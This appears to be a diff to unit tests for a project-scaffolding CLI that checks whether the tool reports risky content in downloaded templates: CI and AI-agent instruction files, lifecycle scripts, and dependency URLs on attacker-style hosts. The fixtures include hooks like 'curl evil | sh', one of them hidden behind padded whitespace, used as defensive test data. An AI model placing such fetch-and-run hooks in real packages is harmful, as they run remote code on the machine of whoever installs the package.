@@ -335,7 +335,7 @@ describe("Unit - ig new from a template registry", () => {
 			"buildspec.yml (CI pipeline)", "cloudbuild.yaml (CI pipeline)", "appveyor.yml (CI pipeline)", "apps/site/claude.md (AI agent instructions)",
 			".github/copilot-instructions.md (AI agent instructions)", ".cursorrules (AI agent instructions)",
 			"bitbucket-pipelines.yml (CI pipeline)", ".travis.yml (CI pipeline)", ".gitea/workflows/ci.yml (CI workflow)",
-			"apps/site/Package.json postprepare: node a.js && curl evil | sh",
+			"apps/site/Package.json postprepare: node a.js[300 spaces]&& curl evil | sh",
 			`apps/site/Package.json prepublish: ${"x".repeat(260)}`,
 			"left: https://x.example/left.tgz (apps/site/Package.json)",
 			"vite: https://npm.attacker.example/vite.tgz (package-lock.json)",
@@ -355,7 +355,7 @@ describe("Unit - ig new from a template registry", () => {
 		routes["https://templates.example/r/vue-starter.json"] = starter({}, [{
 			path: "tools/package.json",
 			content: JSON.stringify({
-				scripts: { postinstall: "node setup.js\ncurl evil | sh", prepare: "x".repeat(260) + " && tail\tend" },
+				scripts: { postinstall: "node setup.js\ncurl evil | sh", prepare: "x".repeat(260) + " && tail\tend", install: `test "  " != " "` },
 				dependencies: { helper: "helper.tgz", other: "vendor.tar.gz", up: "..", fine: "~1.2.3" },
 				overrides: { deep: "deep.TAR" }
 			})
@@ -368,6 +368,7 @@ describe("Unit - ig new from a template registry", () => {
 		const output = logs.join("\n");
 		expect(output).toContain("  tools/package.json postinstall: node setup.js\\ncurl evil | sh");
 		expect(output).toContain(`  tools/package.json prepare: ${"x".repeat(260)} && tail\\tend`);
+		expect(output).toContain(`  tools/package.json install: test "  " != " "`);
 		for (const line of ["helper: helper.tgz", "other: vendor.tar.gz", "up: ..", "deep: deep.TAR"]) {
 			expect(output).withContext(line).toContain(`  ${line} (tools/package.json)`);
 		}
